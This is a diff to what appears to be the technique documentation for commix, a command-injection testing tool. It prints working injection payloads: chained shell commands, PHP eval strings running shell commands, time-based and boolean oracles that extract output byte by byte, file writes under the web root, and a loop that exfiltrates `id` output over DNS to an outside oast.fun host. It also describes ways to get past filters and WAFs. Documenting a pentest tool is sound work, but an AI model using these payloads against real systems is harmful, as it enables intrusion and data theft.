@@ -125,8 +125,62 @@ be recognised in the response. On a Unix-like target the marker and the command 
 each other in one command line:
 
 ```bash
-127.0.0.1;echo TAG$((51+48))$(echo TAG)TAG;
+127.0.0.1;printf %s\\040 TAG$((51+48))$(printf TAG)TAG;
 ```
+
+Every POSIX payload prints with `printf` - one space to each word, the joining `echo` does - because
+`printf` prints its arguments as they are. `echo` does not: on the shell `/bin/sh` usually is
+(`dash`) it reads backslashes as escapes, so an output of `C:\temp\new` came back as a tab and a line
+break and a `\c` cut the closing markers off, and on every shell an output starting `-n` is taken
+for an option. The format itself is picked once per run out of four spellings of the one thing -
+the space behind the conversion written as POSIX printf's own `\\040` or `\\40`, one to three octal
+digits being read either way, and that space falling before each word rather than after, which
+lands outside the markers the output is read between. The bytes are the same whichever comes up, so
+what the four are for is leaving a filter no one string of the format to match. None of them spells
+the conversion `%-s`, which `printf` reads the same as `%s`: a target filtering a bare `-` would
+refuse every payload carrying one, and a filter on `-` is a thing targets do where one on `%s`
+alone is not.
+
+Each payload uses the one command only, so a filter refusing either name refuses the whole
+payload rather than half of it. For a target that refuses `printf` by name, the `printf2echo`
+tamper script turns every payload to `echo` - at the cost of what `echo` does to such outputs.
+
+The heuristic test that opens the run is the one payload written with both names. It sends the
+same proof three times, once behind each separator, and - unless the run has already had its
+printing chosen for it - prints the first two with `printf` and the last with `echo`, each behind
+its own pair of markers. The last is deliberate: written `;A&B|C`, the shell hands the middle one's
+output to the last rather than back to the page, so the first and the last are the two that can be
+read at all, and those are the two that carry a name each. An answer carrying one name and not the
+other is the target's own word on which it still lets through, and commix says so and offers the
+`printf2echo` script rather than reporting a parameter it could not reach. It is read as what is
+worth trying rather than as something proven - each name went behind a separator of its own, and a
+separator the target does not take answers the same as a name it refuses. Nothing is learned where
+the filter refuses the request outright, since both names travel in the one request.
+
+That is the whole payload by default. The shell's own word splitting hands the output back with every
+run of whitespace a single space and its line breaks gone, which is the one thing the plain form
+gives up. Reading it exactly as printed takes a more complex payload, so it is the user's choice,
+made once per target before the first command they asked for runs - never over an output already
+read, since the only way to read that again is to run the command again, and a command with an
+effect of its own would have it twice. commix first asks the target whether it has `awk`, by name and
+without running it (`command -v awk`); only where it does is the question put:
+
+```text
+Do you want to preserve whitespace in command output? (more complex payloads) [y/N]
+```
+
+Answering `y` sends every command with its output handed to `awk` as an argument, its line breaks
+marked and put back on this side. It is a payload several times the length of the plain one and
+spells out `awk`, `LC_ALL`, `BEGIN`, `gsub` and `ARGV`, which is what a filter or a WAF in front of the
+target can be watching for - so it is never sent unasked, and under `--batch` neither the question
+nor the `awk` check is sent unless `--answers` names it with a yes. Each command runs exactly once in
+the form chosen. Where a filter refuses the more complex payload outright, so that nothing at all
+comes back, commix says so and reads the rest of the target the plain way.
+
+The question is not put where there is no such payload to ask for: a Windows target, `--interpreter`,
+and a run with a tamper script applied all keep to the one form they have. The other techniques -
+boolean-based, time-based, file-based and the tempfile fallback - read the output a byte at a time
+and hand it back exactly as printed whatever the answer.
 
 cmd.exe expands no arithmetic inside an argument and its `echo` prints quote characters literally,
 so on Windows the value is read out of a `for /f` loop and printed by `set /p`, which writes its
@@ -145,6 +199,14 @@ Command execution follows the same shape, with the command in place of the sum:
 Only `&`, `&&`, `|` and `||` chain a command in cmd.exe. `;`, a newline and Ctrl-Z do not, so those
 separators are not tried against a Windows target at all - what they would produce is another
 argument of the target's own command, not a command of ours.
+
+A page is read back the way a browser reads one, with the entities it carries resolved - which is
+what makes a marker findable where the target escaped the payload on its way into the page. A
+per-cent escape is read the same way, except where reading one would reach into a marker: an output
+ending in `%` and a marker beginning `EF` would otherwise be read as the single byte `%EF` stands
+for, leaving no marker to be found and the command reported as one that printed nothing. Read that
+way only when the marker survives it, a per-cent sign a command printed comes back as the character
+it printed.
 
 #### 2. Dynamic Code Evaluation
 
@@ -187,11 +249,13 @@ This technique uniquely combines elements of both command injection and code inj
 ##### On Unix-like and on Windows targets
 
 The place reached is the same - the application’s own interpreter - but the commands inside it are the target
-shell's. On a Unix-like target the parts are chained inside one backtick expression, or concatenated
-as separate ones:
+shell's. Each is handed to the interpreter's own execution function as a string literal, so that a
+`$` or a backtick the command carries reaches the shell rather than being read on the way: written
+into the string the backtick operator reads, `printf a$c` ran as `printf a`, and a command carrying
+a backtick closed the string, so nothing ran at all:
 
 ```bash
-print(`echo TAG`.`echo $((51+48))`.`echo TAG`.`echo TAG`)
+print(shell_exec('echo TAG').shell_exec('echo $((51+48))').shell_exec('echo TAG').shell_exec('echo TAG'))
 ```
 
 On Windows they are chained with `&`, since a newline chains nothing in cmd.exe, and the value is
@@ -199,11 +263,21 @@ read out of a `for /f` loop so that it lands on a line of its own - `set /a` pri
 without one, and the marker either side of it has to stay separable:
 
 ```bash
-print(`echo TAG&for /f "tokens=* eol=" %i in ('cmd /c "set /a (51+48)"') do @echo %i&echo TAG&echo TAG`);
+print(shell_exec('echo TAG&for /f "tokens=* eol=" %i in (\'cmd /c "set /a (51+48)"\') do @echo %i&echo TAG&echo TAG'));
 ```
 
-Because a Windows target ends its lines with CRLF, commix reads the markers back with the line break
-counting as the single space it separates them by.
+Where a [tamper script](https://github.com/commixproject/commix/wiki/Usage#available-tamper-scripts)
+is rewriting the payload, the backtick operator is used instead and the command is the interpreter's
+to read. Every script written for this grammar is written around that operator - the one answering a
+sink that rejects a quote of either kind could not carry the literal's own quotes at all - so the
+older form is what those runs send, at the cost of the two characters above.
+
+The markers are read back with each kind of line break told apart from the others: a carriage
+return a command printed is a byte of its output like any other, and marked as the same thing a
+newline is marked as it came back as a newline. A Windows target's CRLF counts as the one break it
+is rather than as two. Only the newlines an output ends with come off, the way a command
+substitution drops them - so an output ending in a CRLF hands back the carriage return that break
+left behind, the same as an output ending in one on its own does.
 
 This technique blends command injection with aspects of code injection, and when exploited successfully, can offer the attacker significant control over the target system.
 
@@ -265,6 +339,13 @@ Nothing of the output comes back, but an application that branches on whether th
 answers one question about what happened. A question with a yes and a no is all a search needs, so
 each byte of the output is found by halving the range its ordinal sits in.
 
+Where the output repeats itself, the bytes already read are halved instead of the whole range - a
+path, an identifier or a listing says the same things over again, and the second half of such an
+output is far cheaper to read than the first. It is only done where the repetition is there to be
+used: asking about that smaller set and being wrong costs the questions it took plus the halving it
+was meant to save, so an output of mostly distinct bytes is read the plain way rather than the
+clever one.
+
 It is the cheapest of the blind techniques: every question costs one request and no delay at all,
 where the time-based technique pays a `sleep` for each one. Because nothing is being measured,
 requests may also overlap freely - `--threads` speeds it up in a way it cannot speed up a technique
@@ -280,15 +361,19 @@ Where the automatic reading is not enough, say what a true answer looks like:
 
 | Option | A true answer is one where |
 |--------|----------------------------|
-| `--string=STR` | the page contains `STR` |
-| `--not-string=STR` | the page does not contain `STR` |
-| `--regexp=RE` | the page matches `RE` |
+| `--string=STR` | the response contains `STR` |
+| `--not-string=STR` | the response does not contain `STR` |
+| `--regexp=RE` | the response matches `RE` |
 | `--code=N` | the response status is `N` |
 
 > [!NOTE]
 > - Anchor a `--string` to where the result is printed rather than to its words alone. A page that
 >   explains itself carries those words in its prose too, and a pattern matching those matches every
 >   response.
+> - The response is its headers as well as its body, so an answer the application carries in a
+>   `Set-Cookie`, a `Location` or any header of its own is as usable as one it renders.
+> - `--regexp` is matched without regard to case, and `^` and `$` read the lines of the response
+>   rather than the whole of it.
 > - Detection asks the target to print something unguessable and measure it, so a page that merely
 >   differs between two requests is not mistaken for one that ran a command.
 > - Which separator carries the answer matters more here than elsewhere. With `;` every command runs
@@ -338,7 +423,7 @@ delay by a comparison, so the response is delayed only when the comparison holds
 a delay into a single bit of information.
 
 ```bash
-127.0.0.1;RYU=$(echo SSJHFA);RYU1=${#RYU};sleep $((5*(6==$RYU1)));
+127.0.0.1;RYUS=$(printf SSJHFA);RYUS1=${#RYUS};sleep $((5*(6==$RYUS1)));
 ```
 
 The comparison is evaluated inside shell arithmetic, so the payload needs no `if`/`then`/`fi` keywords and no operator beyond its own separator. 
@@ -377,7 +462,7 @@ instead of to the shell: the command runs inside the string being evaluated, the
 its output, and the delay is conditional on the measurement.
 
 ```php
-test{${sleep(5*(6==strlen(rtrim(`echo SSJHFA`))))}}
+test{${sleep(5*(6==strlen(rtrim(`echo SSJHFA`, chr(10)))))}}
 ```
 
 Three things follow from the measuring happening in the interpreter rather than the shell:
@@ -387,13 +472,16 @@ Three things follow from the measuring happening in the interpreter rather than 
 - **One payload serves both operating systems.** `strlen` and `ord` answer the same on either, and
   the shell underneath is only ever asked to run the command - where a command payload needs an
   entirely separate cmd.exe form, this one needs none.
-- **Trailing newlines are dropped.** A shell's command substitution drops them, so `rtrim` makes the
-  length reported here the length every other technique reports for the same command.
+- **Trailing newlines are dropped, and nothing else is.** A shell's command substitution drops
+  them and stops at the first byte that is not one, so the trim is asked for that byte alone -
+  `rtrim(..., chr(10))` rather than a bare `rtrim()`, which takes a space or a tab the command
+  printed along with them. The length reported here is then the length every other technique
+  reports for the same command.
 
 Characters are recovered the same way, one comparison at a time:
 
 ```php
-test{${sleep(5*(76<=ord(substr(rtrim(`uname`),0,1))))}}
+test{${sleep(5*(76<=ord(substr(rtrim(`uname`, chr(10)),0,1))))}}
 ```
 
 Although slower due to its indirect nature, this technique is effective in **highly restrictive environments** where output channels are blocked or sanitized.
@@ -433,7 +521,7 @@ Only the writing differs. A Unix-like target redirects, and the marker or the co
 straight into the file under the web root:
 
 ```bash
-127.0.0.1;echo TAG >/var/www/html/OUT.txt;
+127.0.0.1;printf TAG >/var/www/html/OUT.txt;
 127.0.0.1;whoami >/var/www/html/OUT.txt;
 ```
 
@@ -504,14 +592,14 @@ reads back to that length - the same yes/no the boolean-based technique asks, ca
 question already known to hold and one already known not to:
 
 ```bash
-;GHX=$(echo GLQESS >/tmp/PAAOAV.txt);GHX1=$(cat /tmp/PAAOAV.txt);[ 6 -eq ${#GHX1} ];
+;GHXP=$(echo GLQESS >/tmp/PAAOAV.txt);GHXP1=$(cat /tmp/PAAOAV.txt);[ 6 -eq ${#GHXP1} ];
 ```
 
 Once that reads correctly both ways, extraction bisects the same file through the oracle - its
 length, then each byte's ordinal:
 
 ```bash
-;GHX=$(cat /tmp/PAAOAV.txt);[ ${#GHX} -ge 6 ];
+;GHXP=$(cat /tmp/PAAOAV.txt);[ ${#GHXP} -ge 6 ];
 ;[ 98 -le $(printf '%d' "'$(cut -c1 /tmp/PAAOAV.txt)") ];
 ```
 
@@ -544,7 +632,7 @@ delay-based way described below:
 payload:
 
 ```bash
-127.0.0.1;FIR=$(echo KEATOU >/tmp/KTMUXL.txt);FIR=$(cat /tmp/KTMUXL.txt);FIR1=${#FIR};sleep $((5*(6==${FIR1})));
+127.0.0.1;FIRJ=$(echo KEATOU >/tmp/KTMUXL.txt);FIRJ=$(cat /tmp/KTMUXL.txt);FIRJ1=${#FIRJ};sleep $((5*(6==${FIRJ1})));
 ```
 
 By adjusting the comparison and measuring delays, the contents are recovered
@@ -556,7 +644,7 @@ The same two steps, asked of the language instead of the shell - the write and t
 joined by the language's own concatenation operator, so both happen inside the one expression:
 
 ```php
-test{${`echo KEATOU >/tmp/KTMUXL.txt`.sleep(5*(6==strlen(rtrim(`cat /tmp/KTMUXL.txt`))))}}
+test{${`echo KEATOU >/tmp/KTMUXL.txt`.sleep(5*(6==strlen(rtrim(`cat /tmp/KTMUXL.txt`, chr(10)))))}}
 ```
 
 Because the language indexes the text itself, the file keeps the command's output as it was
@@ -564,7 +652,7 @@ written. Nothing rewrites it as a list of decimals first, and nothing on the tar
 beyond a redirect and a `cat`:
 
 ```php
-test{${sleep(5*(76<=ord(substr(rtrim(`cat /tmp/KTMUXL.txt`),0,1))))}}
+test{${sleep(5*(76<=ord(substr(rtrim(`cat /tmp/KTMUXL.txt`, chr(10)),0,1))))}}
 ```
 
 ##### On Windows targets
@@ -693,7 +781,7 @@ a statement, the chunks go out from a loop, which knows how many there are and s
 label:
 
 ```bash
-127.0.0.1;VAR=$( (id)|od -An -v -tx1|tr -d ' \n');t=$(( (${#VAR} + 59) / 60 ));i=1;n=1;r(){ nslookup $1;getent hosts $1;host $1;ping -c1 $1;};while [ $i -le ${#VAR} ];do r $n-$t.$(echo $VAR|cut -c$i-$((i+59))).7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun;i=$((i+60));n=$((n+1));done;
+127.0.0.1;VARR=$( (id)|od -An -v -tx1|tr -d ' \n');t=$(( (${#VARR} + 59) / 60 ));i=1;n=1;r(){ nslookup $1;getent hosts $1;host $1;ping -c1 $1;};while [ $i -le ${#VARR} ];do r $n-$t.$(echo $VARR|cut -c$i-$((i+59))).7rnw6agt9u4zv3gncctpuei8nm3s5l7ub.oast.fun;i=$((i+60));n=$((n+1));done;
 ```
 
 Where it does not - `&`, `&&`, `|`, `||` - there is no second statement to write, so the whole thing
@@ -761,7 +849,7 @@ and the number of such positions is stated alongside the retrieved output.
 | Length comparison | `[ n -le $len ]` | `if %i GEQ n` |
 | Character comparison | `printf '%d'` on the character, brought back into the range a byte has - or `od -A n -t u1` where the separator is a pipe and no variable survives to hold it | UTF-8 byte values read via `[Text.Encoding]::UTF8.GetBytes()` in PowerShell, compared numerically |
 | Writing a file | `>` redirection | `powershell.exe Set-Content`, or `>` for command output |
-| Stored output for a temporary file | the text itself, read with `cut`/`awk` | one decimal per character, read by position |
+| Stored output for a temporary file | the text itself, indexed by byte with `awk` across the whole of it - a newline is a position like any other | one decimal per character, read by position |
 | Trailing junk from the application | ` #` ends the payload | `&rem ` ends the payload |
 | Out-of-band clients | `curl`, `wget`, `python`, name lookup | `curl.exe`, name lookup, `powershell` |
 | Out-of-band output | request body, or DNS labels | the same, with PowerShell doing the encoding |
